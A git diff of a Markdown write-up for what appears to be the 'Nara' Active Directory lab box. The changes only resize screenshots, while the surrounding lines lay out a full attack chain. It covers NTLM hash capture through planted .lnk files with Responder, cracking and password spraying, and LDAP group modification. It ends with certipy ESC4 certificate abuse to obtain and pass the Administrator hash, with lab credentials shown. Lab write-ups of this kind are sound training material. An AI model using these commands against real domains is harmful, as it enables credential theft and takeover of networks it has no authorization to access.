@@ -164,7 +164,7 @@ smb: \>
 
 We managed to access the nara shares, and we downloaded the `important.txt` file from the SMB shares. We checked out two documents in the shares, but they were empty. But wait—let’s see what that important txt file has in store for us.
 
-<img width="1706" height="482" alt="Nara Recon screenshot 2" src="https://github.com/user-attachments/assets/d534bd37-0116-4920-a2a8-de8d910ce74e" />
+<img width="986" height="304" alt="Nara Recon screenshot 2" src="https://github.com/user-attachments/assets/d534bd37-0116-4920-a2a8-de8d910ce74e" />
 
 Based on the message we received, it looks like the shared document folder is where files are kept and executed quickly. This means we have read and write permissions,pretty cool, right? This is where `ntlm_theft` comes into play. If you don’t have the tools yet, you can grab them using this <a href="https://github.com/Greenwolf/ntlm_theft/blob/master/ntlm_theft.py" target="_blank">link-here</a>.
 
@@ -199,7 +199,7 @@ Generation Complete.
 
 We will be using the `.lnk` extension so, let’s head back to the shared document and don't forget to start your responder to capture the ntlmv2 hash.
 
-<img width="1219" height="376" alt="Nara Recon screenshot 3" src="https://github.com/user-attachments/assets/e8ed9eed-9e3b-4725-a360-18c3af49b675" />
+<img width="986" height="304" alt="Nara Recon screenshot 3" src="https://github.com/user-attachments/assets/e8ed9eed-9e3b-4725-a360-18c3af49b675" />
 
 ```sudo responder -I tun0```
 
@@ -223,17 +223,17 @@ smb: \Documents\>
 
 We can see that our file has been uploaded, so let’s check our responder and see if we get any response.
 
-<img width="1061" height="362" alt="Nara Recon screenshot 4" src="https://github.com/user-attachments/assets/3e174cd3-a8de-46a0-b24c-16a68002a09f" />
+<img width="986" height="304" alt="Nara Recon screenshot 4" src="https://github.com/user-attachments/assets/3e174cd3-a8de-46a0-b24c-16a68002a09f" />
 
 Ok, the response indicating that the hash has been previously captured, that’s accurate, that's why the ntlmv2 hash didn't showed up. But no worries. Another way to capture the hash is by using `impacket-smbserver`.
 
-<img width="1716" height="305" alt="Nara Recon screenshot 5" src="https://github.com/user-attachments/assets/cfff656d-1d0c-421d-b074-7fff95fb1aae" />
+<img width="986" height="304" alt="Nara Recon screenshot 5" src="https://github.com/user-attachments/assets/cfff656d-1d0c-421d-b074-7fff95fb1aae" />
 
 ```impacket-smbserver -smb2support share .```
 
 We’ve identified that the hash belongs to the user `Tracy.White`. Let’s save it in a file and use `hashcat` to crack it.
 
-<img width="1427" height="632" alt="Nara Recon screenshot 6" src="https://github.com/user-attachments/assets/75b2c474-9e6f-4e0c-a9dc-a5d028e17aec" />
+<img width="986" height="304" alt="Nara Recon screenshot 6" src="https://github.com/user-attachments/assets/75b2c474-9e6f-4e0c-a9dc-a5d028e17aec" />
 
 Boom! We’ve got the password! Now, let’s try it out on SMB and see if it works. Here comes the moment of truth.
 
@@ -258,23 +258,23 @@ Woohoo! We can see the shares now, but it turns out they’re the same ones we f
 
 Let’s give it another shot and use `netexec` for a password spray. Who knows, maybe we can log in with evil-winrm this time.
 
-<img width="1153" height="326" alt="Nara Recon screenshot 7" src="https://github.com/user-attachments/assets/2857696a-5f7a-4575-8c93-120a4cc1fd0d" />
+<img width="986" height="304" alt="Nara Recon screenshot 7" src="https://github.com/user-attachments/assets/2857696a-5f7a-4575-8c93-120a4cc1fd0d" />
 
 ```sudo nxc winrm nara-security.com -u users.txt -p <password>```
 
 No luck but we still have plenty of things to try, so let’s check `ldap` out.
 
-<img width="1296" height="326" alt="Nara Recon screenshot 8" src="https://github.com/user-attachments/assets/3f19278f-1d1b-4d29-84e7-966437a740d9" />
+<img width="986" height="304" alt="Nara Recon screenshot 8" src="https://github.com/user-attachments/assets/3f19278f-1d1b-4d29-84e7-966437a740d9" />
 
 Seems like we can authenticate with `ldap` so this is where `ldapsearch` comes in hehe.
 
-<img width="1176" height="439" alt="Nara Recon screenshot 9" src="https://github.com/user-attachments/assets/39c6df3c-7f63-469c-80f8-e32cc30e1c98" />
+<img width="986" height="304" alt="Nara Recon screenshot 9" src="https://github.com/user-attachments/assets/39c6df3c-7f63-469c-80f8-e32cc30e1c98" />
 
 ```ldapsearch -H ldap://nara-security.com -D 'Tracy.White@nara-security.com' -w 'zqwj041FGX' -b 'dc=nara-security,dc=com' | tee ldap.txt```
 
 Using `ldapsearch` to authenticate worked. As we can see it in the image above, we saved the output of ldapsearch into a file called `ldap.txt`. Now, let’s use cat to check its contents and grep pass to see if we can find any passwords hidden in there.
 
-<img width="767" height="372" alt="Nara Recon screenshot 10" src="https://github.com/user-attachments/assets/4cd45934-110c-4aa7-9420-f48637d0c501" />
+<img width="986" height="304" alt="Nara Recon screenshot 10" src="https://github.com/user-attachments/assets/4cd45934-110c-4aa7-9420-f48637d0c501" />
 
 Nice, bloodhound-python has delivered some useful information. Now, this is where the BloodHound GUI comes into play. We need to upload the files we gathered from bloodhound-python to the BloodHound GUI.
 
@@ -285,35 +285,35 @@ First, start your neo4j in a separate terminal, and do the same for BloodHound u
 
 Make sure to run this in a separate terminal, and you should see the BloodHound GUI pop up.
 
-<img width="1632" height="722" alt="Nara Recon screenshot 11" src="https://github.com/user-attachments/assets/ca13ae97-53da-4b4f-a49d-7f8eb6531335" />
+<img width="986" height="304" alt="Nara Recon screenshot 11" src="https://github.com/user-attachments/assets/ca13ae97-53da-4b4f-a49d-7f8eb6531335" />
 
 All you have to do is authenticate then upload all the `.json` file retrieved from `bloodhound-python`.
 
-<img width="1701" height="722" alt="Nara Recon screenshot 12" src="https://github.com/user-attachments/assets/713195f6-ba3f-4be3-9933-1fbd2fa2f2ff" />
-<img width="1200" height="396" alt="Nara Recon screenshot 13" src="https://github.com/user-attachments/assets/513c68bc-94e8-4943-bd96-c84a6112482c" />
-<img width="1483" height="616" alt="Nara Recon screenshot 14" src="https://github.com/user-attachments/assets/9aee3fb9-cb76-4034-9f10-001e496790d4" />
+<img width="986" height="304" alt="Nara Recon screenshot 12" src="https://github.com/user-attachments/assets/713195f6-ba3f-4be3-9933-1fbd2fa2f2ff" />
+<img width="986" height="304" alt="Nara Recon screenshot 13" src="https://github.com/user-attachments/assets/513c68bc-94e8-4943-bd96-c84a6112482c" />
+<img width="986" height="304" alt="Nara Recon screenshot 14" src="https://github.com/user-attachments/assets/9aee3fb9-cb76-4034-9f10-001e496790d4" />
 
 Now, let’s move to the search bar and search up the user we own `Tracy.White`. Let’s see what information we can get from it.
 
-<img width="739" height="174" alt="Nara Recon screenshot 15" src="https://github.com/user-attachments/assets/0160f2ae-2548-4435-b706-737e7101e7d4" />
-<img width="1147" height="294" alt="Nara Recon screenshot 16" src="https://github.com/user-attachments/assets/7d78025c-82fa-41b3-b5ef-9ab4b6f485c2" />
+<img width="986" height="304" alt="Nara Recon screenshot 15" src="https://github.com/user-attachments/assets/0160f2ae-2548-4435-b706-737e7101e7d4" />
+<img width="986" height="304" alt="Nara Recon screenshot 16" src="https://github.com/user-attachments/assets/7d78025c-82fa-41b3-b5ef-9ab4b6f485c2" />
 
 Right click and mark user as owned.
 
-<img width="943" height="510" alt="Nara Recon screenshot 17" src="https://github.com/user-attachments/assets/8fb0e4bb-8df5-4706-9dfe-6a51971f5be2" />
+<img width="986" height="304" alt="Nara Recon screenshot 17" src="https://github.com/user-attachments/assets/8fb0e4bb-8df5-4706-9dfe-6a51971f5be2" />
 
 After marking it as user own, click on the user to open a side panel. Then, scroll down to `Outbound Object Control` and select `Transitive Object Control`.
 
-<img width="1662" height="742" alt="Nara Recon screenshot 18" src="https://github.com/user-attachments/assets/b9b076cb-603c-436e-a23c-6ef15442b138" />
+<img width="986" height="304" alt="Nara Recon screenshot 18" src="https://github.com/user-attachments/assets/b9b076cb-603c-436e-a23c-6ef15442b138" />
 
 User `Tracy.White` has the privilege to be added as a group member of Remote Access. To gain a better understanding, I’ll move my cursor to `GenericAll` between the two options and right-click. From there, I’ll select `Help`. This will provide guidance on how to exploit this privilege and offer a detailed explanation.
 
-<img width="765" height="336" alt="Nara Recon screenshot 19" src="https://github.com/user-attachments/assets/b4061b39-def9-4d78-883f-3bd3dff3609f" />
-<img width="615" height="493" alt="Nara Recon screenshot 20" src="https://github.com/user-attachments/assets/65912672-327f-4bef-aeb4-f1e0c13f117e" />
+<img width="986" height="304" alt="Nara Recon screenshot 19" src="https://github.com/user-attachments/assets/b4061b39-def9-4d78-883f-3bd3dff3609f" />
+<img width="986" height="304" alt="Nara Recon screenshot 20" src="https://github.com/user-attachments/assets/65912672-327f-4bef-aeb4-f1e0c13f117e" />
 
 Absolutely, that’s why BloodHound is so highly goated, it provides clear explanations and commands for exploitation. I tried using the provided command, but it didn’t work, possibly due to incorrect settings at my end. Since I'm comfortable with `ldapmodify`, I’ll use that to add our current user to the target group
 
-<img width="902" height="340" alt="Nara Recon screenshot 21" src="https://github.com/user-attachments/assets/27c8edc4-81a4-4c80-b7b5-8090c2b31f17" />
+<img width="986" height="304" alt="Nara Recon screenshot 21" src="https://github.com/user-attachments/assets/27c8edc4-81a4-4c80-b7b5-8090c2b31f17" />
 
 Next, I create a file named `groupadd.ldif`, and this is what I include inside the file.
 
@@ -338,15 +338,15 @@ modifying entry "CN=Remote Access,OU=remote,DC=nara-security,DC=com"
 
 So let’s try netexec on it and see.
 
-<img width="1075" height="143" alt="Nara Foothold screenshot 1" src="https://github.com/user-attachments/assets/4c85ba84-cfbd-4f0c-8b65-da43fb573a06" />
+<img width="986" height="304" alt="Nara Foothold screenshot 1" src="https://github.com/user-attachments/assets/4c85ba84-cfbd-4f0c-8b65-da43fb573a06" />
 
 Finally, it’s working! Now let’s dive in and explore freely.
 
-<img width="1237" height="580" alt="Nara Foothold screenshot 2" src="https://github.com/user-attachments/assets/011fee9e-93c2-40e1-9878-8526122f324b" />
+<img width="986" height="304" alt="Nara Foothold screenshot 2" src="https://github.com/user-attachments/assets/011fee9e-93c2-40e1-9878-8526122f324b" />
 
 The excitement is overwhelming. Let’s take a look around, starting by checking the automation file in the Documents directory.
 
-<img width="1704" height="116" alt="Nara Foothold screenshot 3" src="https://github.com/user-attachments/assets/772816b5-be24-4f4d-9bcd-f128913e3136" />
+<img width="986" height="304" alt="Nara Foothold screenshot 3" src="https://github.com/user-attachments/assets/772816b5-be24-4f4d-9bcd-f128913e3136" />
 
 Hmmm window automation hash, that’s pretty cool, we will come back for it, for now let’s read the `user.txt` content.
 
@@ -386,7 +386,7 @@ From here, I decided to explore further. However, after checking the PowerShell 
 
 So I decided to copy the hash and then use `echo` to write it into a file `abzee.txt` which I think is cool and did a little research on how to crack windows automation hash and this is the step I use to successfully crack it.
 
-<img width="1716" height="372" alt="Nara Foothold screenshot 4" src="https://github.com/user-attachments/assets/9364eaa8-c32c-4dbe-b7a7-ac4d580bc3cd" />
+<img width="986" height="304" alt="Nara Foothold screenshot 4" src="https://github.com/user-attachments/assets/9364eaa8-c32c-4dbe-b7a7-ac4d580bc3cd" />
 
 ```
 *Evil-WinRM* PS C:\users\tracy.white\desktop> $password = Get-Content abzee.txt | ConvertTo-SecureString
@@ -397,22 +397,22 @@ So I decided to copy the hash and then use `echo` to write it into a file `abzee
 
 Then, bam gabooom. We decrypted it, but we still don’t know which user owns it. This is where password spraying comes in, using the usernames we gathered earlier.
 
-<img width="1119" height="289" alt="Nara Foothold screenshot 5" src="https://github.com/user-attachments/assets/1d0aa061-aedf-4e48-bf1a-c525c1aa2d61" />
+<img width="986" height="304" alt="Nara Foothold screenshot 5" src="https://github.com/user-attachments/assets/1d0aa061-aedf-4e48-bf1a-c525c1aa2d61" />
 
 Yes, We found the user owner. Let’s use it to log into Evil-WinRM.
 
-<img width="1123" height="399" alt="Nara Foothold screenshot 6" src="https://github.com/user-attachments/assets/a0fa4443-7f26-40b2-a103-0102c017c290" />
+<img width="986" height="304" alt="Nara Foothold screenshot 6" src="https://github.com/user-attachments/assets/a0fa4443-7f26-40b2-a103-0102c017c290" />
 
 I also check around with the new user but didn’t find anything useful. However, when I ran `whoami /all`, I noticed something interesting.
 
-<img width="1400" height="722" alt="Nara Foothold screenshot 7" src="https://github.com/user-attachments/assets/41eddc23-2d5c-4bfe-aa5b-57698922b8ae" />
+<img width="986" height="304" alt="Nara Foothold screenshot 7" src="https://github.com/user-attachments/assets/41eddc23-2d5c-4bfe-aa5b-57698922b8ae" />
 
 Noticing the `Certificate Service DCOM Access` made me think about exploiting ADCS. But how can we determine if it’s truly vulnerable? Unfortunately, downloading anything onto the machine gets flagged and deleted, even tools like `Certify.exe`.
 
 However, this shouldn’t be a problem. We can use `certipy-ad` to check for vulnerabilities and retrieve the template locally, especially since we have the user credentials.
 
-<img width="1193" height="740" alt="Nara Foothold screenshot 8" src="https://github.com/user-attachments/assets/454795f2-1ee6-49aa-b6ed-fd3b32cbe02b" />
-<img width="1596" height="430" alt="Nara Foothold screenshot 9" src="https://github.com/user-attachments/assets/d108defd-45bf-41e9-9d03-7ad117840065" />
+<img width="986" height="304" alt="Nara Foothold screenshot 8" src="https://github.com/user-attachments/assets/454795f2-1ee6-49aa-b6ed-fd3b32cbe02b" />
+<img width="986" height="304" alt="Nara Foothold screenshot 9" src="https://github.com/user-attachments/assets/d108defd-45bf-41e9-9d03-7ad117840065" />
 
 ```
 certipy-ad req -username "Jodie.Summers" -p "hHO_S9gff7ehXw" -template NaraUser -dc-ip 192.168.209.30 -ca NARA-CA -upn 'Administrator@nara-security.com' -dns Nara.nara-security.com -debug
@@ -424,7 +424,7 @@ We can clearly see the message indicating that ESC4 has dangerous permissions.
 
 Now time to exploit and get the `administrator` hash since we have gotten the template name let’s request a certificate.
 
-<img width="1553" height="288" alt="Nara Privilege Escalation screenshot 1" src="https://github.com/user-attachments/assets/d3c1866d-6cc4-4fc2-b364-2864302700d6" />
+<img width="986" height="304" alt="Nara Privilege Escalation screenshot 1" src="https://github.com/user-attachments/assets/d3c1866d-6cc4-4fc2-b364-2864302700d6" />
 
 ```
 certipy-ad req -username "Jodie.Summers" -p "hHO_S9gff7ehXw" -template NaraUser -dc-ip 192.168.209.30 -ca NARA-CA -upn 'Administrator@nara-security.com' -dns Nara.nara-security.com -debug
@@ -451,14 +451,14 @@ Certipy v4.8.2 - by Oliver Lyak (ly4k)
 
 Just look at that hash it’s practically smiling at us 😂. So let’s confirm with netexec.
 
-<img width="1087" height="116" alt="Nara Privilege Escalation screenshot 2" src="https://github.com/user-attachments/assets/583421ae-a992-45d0-9d5c-808588c50b77" />
+<img width="986" height="304" alt="Nara Privilege Escalation screenshot 2" src="https://github.com/user-attachments/assets/583421ae-a992-45d0-9d5c-808588c50b77" />
 
 `sudo nxc winrm nara-security.com -u administrator -H d35c4ae45bdd10a4e28ff529a2155745`
 
 Let’s log in with `evil-winrm`.
 
-<img width="1195" height="461" alt="Nara Privilege Escalation screenshot 3" src="https://github.com/user-attachments/assets/28d5e668-06fa-4ec3-9789-1859c8ebbaba" />
-<img width="1123" height="347" alt="Nara Privilege Escalation screenshot 4" src="https://github.com/user-attachments/assets/eb3ee811-f35a-4cb2-8b4f-752015e85fb9" />
+<img width="986" height="304" alt="Nara Privilege Escalation screenshot 3" src="https://github.com/user-attachments/assets/28d5e668-06fa-4ec3-9789-1859c8ebbaba" />
+<img width="986" height="304" alt="Nara Privilege Escalation screenshot 4" src="https://github.com/user-attachments/assets/eb3ee811-f35a-4cb2-8b4f-752015e85fb9" />
 
 If you’ve made it this far, thank you for reading! If you have any questions or feedback about my write-up, feel free to reach out to me on <a href="https://twitter.com/AbzeeSaminu" target="_blank">Twitter</a> or <a href="https://www.linkedin.com/in/abzee-saminu-5ba253236/" target="_blank">LinkedIn</a>.
 
